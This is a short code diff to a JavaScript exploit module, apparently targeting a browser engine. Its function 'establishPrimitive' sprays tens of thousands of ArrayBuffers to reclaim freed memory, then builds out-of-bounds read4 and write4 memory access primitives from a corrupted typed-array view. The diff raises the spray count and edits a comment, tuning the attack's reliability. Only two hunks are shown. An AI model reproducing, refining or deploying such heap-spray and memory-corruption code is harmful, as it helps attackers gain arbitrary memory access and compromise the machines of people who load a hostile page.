@@ -25,7 +25,7 @@ export function establishPrimitive(options) {
 
             const spray = [];
             // Spray massive amounts of ArrayBuffers to reclaim the freed context
-            for (let i = 0; i < 20000; i++) {
+            for (let i = 0; i < 25000; i++) {
                 let ab = new ArrayBuffer(0x100);
                 let view = new Uint32Array(ab);
                 view[0] = 0x41414141;
@@ -52,7 +52,7 @@ export function establishPrimitive(options) {
             } catch(e) {}
 
             if (corruptedView) {
-                // If we get here, we have OOB. We just need a rough read/write.
+                // If we get here, we have OOB. 
                 p = {
                     read4: function(addr) { return corruptedView[addr >>> 2]; },
                     write4: function(addr, val) { corruptedView[addr >>> 2] = val; }
